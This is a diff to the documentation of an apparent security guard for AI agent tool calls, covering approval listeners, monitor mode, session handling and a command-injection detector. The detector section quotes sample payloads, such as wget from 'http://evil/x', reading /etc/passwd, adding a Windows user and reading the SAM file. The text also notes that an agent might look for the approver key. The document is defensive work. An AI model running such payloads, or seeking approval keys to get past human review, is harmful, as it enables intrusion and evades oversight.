@@ -10,6 +10,66 @@
 
 All three use the same engine (`adapters/inbound/guard` → `core/app`).
 
+### Deciding a held call on the local guard
+
+The proxy port answers the agent and nothing else, so a held call cannot be
+decided there. `--api-listen 127.0.0.1:8788` adds a second listener with the
+approval routes of the Scan API and, with `--store-dir`, its decision search:
+
+```sh
+CIGUA_APPROVER_KEYS="me=$(openssl rand -hex 24)" \
+  cigua guard --local --upstream URL --config DIR \
+  --api-listen 127.0.0.1:8788 --store-dir ~/.cache/cigua/decisions
+```
+
+`cigua approvals list --api http://127.0.0.1:8788` then lists the held calls,
+and `approve` or `deny` decides one (key: `CIGUA_APPROVER_KEY`). The agent
+repeats its request and the approved call passes once. Without the flag, a
+held call on the local guard cannot be approved, so `approve` refuses what
+`strict` refuses. Without `--store-dir` the guard prints only the decisions
+that are not `allow`; the store directory is created for its owner alone.
+
+The agent under the guard runs on the same host, so
+([ADR-0091](adr/0091-approvals-on-the-local-guard.md)):
+
+- the listener scans nothing and takes no tool call, grant or quarantine, and
+  the proxy port serves no approval route;
+- the guard does not start it without an approver key, on an address beyond
+  this host, or with `--upstream` pointing back at it; no flag takes a key;
+- a tool call that names the listener's port is blocked in every flow mode;
+- **the approver key is what stops an agent.** Keep it out of the agent's
+  environment and files: run the agent from another shell, and as another user
+  or in a sandbox when the agent may look for it. With one user this is weaker
+  than a separate reviewer ([known gaps](known-gaps.md#one-user-on-a-developers-machine)).
+
+### Monitor mode, and a call nobody answers
+
+**`flow.mode: monitor` enforces nothing of flow control.** It records on the
+decision which arguments of a call came from untrusted content, and the call
+passes: the planted recipient gets the message. A session that read a flagged
+prompt injection is not held either (the profile's default action applies to
+the content itself). Use it to count what `approve` would ask, then change the
+mode. These still apply under `monitor`, because they are not flow control:
+
+- `deny`, argument constraints, `defaultAction` and `requireApproval`;
+- the detectors, as the `SecurityProfile` sets them;
+- grants, quarantine, and a call that names the guard's approval listener;
+- untrusted content whose flow state cannot be recorded is blocked.
+
+Under `approve`, a call that waits for a person is never released by time or by
+a failure:
+
+| What happens | The call | What the agent is told |
+|---|---|---|
+| Nobody answers | Stays held. The pending approval expires after 1 hour; the next attempt asks again | `pending human approval <id>` |
+| Approved, but not retried within 1 hour | Held again, with a new approval | `pending human approval <id>` |
+| The approval store fails | Refused | `no approval was requested (approval store error)` |
+| The agent already has 100 pending approvals | Refused | `no approval was requested` and the limit |
+| Denied | The same call stays refused for 1 hour | `denied by <approver>` |
+
+With no `AgentPolicy` at all the local guard decides no tool call, whatever
+this section says. Write one before you rely on any of it.
+
 ## Protocols
 
 The guard inspects by default ([ADR-0015](adr/0015-inspect-by-default.md)):
@@ -532,11 +592,17 @@ that `--paranoia 2` and up add are not read this way.
   with its space, which no shell reads as a substitution, and Python's `ord`
   and `chr` outside PHP and away from constants.
 
-**A separator and one command is an injection (coraza-crs 0.10.0).** `; id`,
-`& net user x y /add` or `&& type C:\Windows\repair\SAM` as a whole value is
-`CG-CODE-001`; CRS knows few of them. The value has to be nothing else, so a
-sentence, a line of a script or a table cell is not one (`breakout.go`). It does
-not apply to the command argument of a shell tool.
+**A value that ends a command and adds one is an injection (coraza-crs 0.11.0,
+[ADR-0090](adr/0090-command-injection-by-form.md)).** `127.0.0.1; wget
+http://evil/x`, `x$(id)`, `"; cat${IFS}/etc/passwd; "` or `%0Aid` in an argument is
+`CG-CODE-001`, whatever program is named. A small shell reader (`shellform.go`)
+looks for a separator, a line break or a substitution and for something a shell
+runs behind it, in each quoting and under each encoding. It does not read an
+argument that is declared as a command or a program (`command`, `script`, `code`
+and names that end in them) or the text of a file (`content`, `new_string`), and it
+leaves sentences and documents alone, except in an argument that holds one name,
+such as `host` or `path`. A command alone (`id`) breaks out of nothing and is not
+reported. A prompt or a reply is read only when it is one such line.
 
 The other rules of the set apply as before. What this costs is in the
 [known gaps](known-gaps.md#sql-and-code-written-whole-are-judged-by-what-an-injection-leaves-behind).
@@ -863,7 +929,8 @@ does not say.
 every later privileged or egress call of the session for approval, or refuses it
 under `flow.mode: strict`, whatever its arguments. The hit is `flagged_session`.
 Read and write calls and the conversation go on. The mark lasts 30 minutes from
-the last flagged content.
+the last flagged content. A call held this way names the finding and the content
+it was in ([why a call was held](console.md#why-a-call-was-held)).
 
 The settings cover the ids of the category `prompt_injection` (without
 `CG-PI-006`) and `CG-AG-001`, and only where the profile's `defaultAction` would
@@ -1455,6 +1522,60 @@ identity. Only the text format (Envoy's default) is read: the JSON format
 (Envoy 1.38.0, changelog, 2026-04-23) gives no identity. `FuzzXFCC` runs in
 `make fuzz`.
 
+#### The connection as a session
+
+With `-session-from-connection`, ext_proc traffic gets one session per
+downstream connection of the gateway ([ADR-0044 amendment
+4](adr/0044-session-identity.md#amendment-4-2026-12-29-the-envoy-instance-is-the-ext_proc-peer)).
+The id is `conn:` and a SHA-256 over the address of the Envoy that sends
+the ext_proc stream and Envoy's `connection.id`, `source.address` and
+`source.port`; decisions record `session_source: connection`. Every guard
+replica derives the same id. It needs:
+
+- an authenticated gateway (`-gateway-id`, or local mode): attributes of
+  another peer give no session;
+- the three attributes. Standalone Envoy:
+  `request_attributes: [xds.route_name, xds.cluster_name, xds.virtual_host_name, connection.id, source.address, source.port]`.
+  Envoy Gateway, in the EnvoyExtensionPolicy:
+  `request: {body: Buffered, attributes: [xds.route_name, connection.id, source.address, source.port]}`.
+
+With one of them missing there is no connection session, and the request is
+resolved as without the flag. A claim and the `-session-header` come before
+the connection. An AgentPolicy with `sessionKeys` never takes it: a request
+without its claim stays `unsigned`.
+
+**Use it only where the agent does not control its connections** (a
+framework or a sidecar holds them). An agent that opens a new connection
+starts a new session. A client that opens a connection per call, as many
+MCP and HTTP clients do, gets a new session each time: once the agent has
+read untrusted content, a privileged call on a new connection is held as
+`unknown_session` (seen on 2026-12-29 with Envoy 1.40.2: a second
+`tools/call` on a connection of its own was held for approval after an
+earlier one had read the server's reply). Untrusted content read on the old
+connection holds the new
+session only until the new session has traffic of its own, such as a
+scanned prompt; after that only the values in that session's own history
+are tracked. Signed session claims do not have this limit. It also has
+these:
+
+- Without the flag, an agent with no session keeps one flow state for all
+  its traffic; with it, the state is split by connection. A connection pool
+  or an HTTP/2 connection that several tasks share merges them; one task
+  over several connections splits.
+- The Envoy instance is the address the guard sees. Envoys behind one
+  address (a NAT, a proxy or a sidecar between Envoy and the guard, or two
+  local Envoys over loopback or a Unix socket) are one instance to it, and
+  two of their connections share a session when `connection.id` and the
+  client's address and port all match.
+- `connection.id` starts again when Envoy restarts. A new Envoy pod with a
+  reused address can repeat an earlier id, which takes over that session's
+  state when the client address and port match too.
+- A proxy in front of the gateway that pools connections merges the tasks
+  of each agent behind it (identities stay apart).
+- Istio ambient waypoints are not covered: what a waypoint sends as these
+  attributes was not measured, and the guard trusts a waypoint only with
+  ext_proc mTLS.
+
 **Route and server.** The route (GatewayPolicy `targetRef`: profile, MCP
 authorization, token budget, credential audience) is Envoy's
 `xds.route_name` attribute, or `xds.virtual_host_name` when the route has no
@@ -1574,12 +1695,13 @@ first of these that applies:
   any of its sessions. AgentPolicy `spec.a2aBinding: session` binds them
   to that identity's session: another session is blocked as `CG-AG-005`,
   and an exchange that names an A2A id needs a verified session (claim,
-  gateway or key; B236, [ADR-0048](adr/0048-a2a-ids-bound-to-identity.md#amendment-2-2026-12-10-binding-per-verified-session-b236)).
+  gateway, connection or key; B236, [ADR-0048](adr/0048-a2a-ids-bound-to-identity.md#amendment-2-2026-12-10-binding-per-verified-session-b236)).
   A delegate the owner's policy lists (`spec.a2a.delegates`) uses them
   from any of its own sessions.
-- The gateway's downstream connection as a session source is designed and
-  not built: the design takes the Envoy instance from `xds.node`, which
-  Envoy Gateway does not let ext_proc ask for ([ADR-0044 amendment 3](adr/0044-session-identity.md#amendment-3-2026-12-10-the-downstream-connection-designed-b236)).
+- `cigua-guard -session-from-connection` (chart
+  `guard.sessionFromConnection`, off by default) takes the gateway's
+  downstream connection as the session where no claim or session header
+  gave one. See [the connection as a session](#the-connection-as-a-session).
 - A sub-agent's parent session counts when the claim signs it (`act`, with
   the root session in `txn`), under `sessionSource: client`, or in a
   gateway or key session when the caller's identity was already recorded
@@ -1605,7 +1727,7 @@ such as U+00A0, is part of the key (B483):
 ```sh
 kubectl -n cigua-system create secret generic cigua-session-keys \
   --from-literal=hook-2026="$(openssl rand -base64 48)"
-helm upgrade cigua deploy/helm/cigua --set guard.sessionKeysSecret=cigua-session-keys
+helm upgrade cigua deploy/helm/cigua --reuse-values --set guard.sessionKeysSecret=cigua-session-keys
 ```
 
 Give the hook the same value as `CIGUA_SESSION_KEY` and the id as
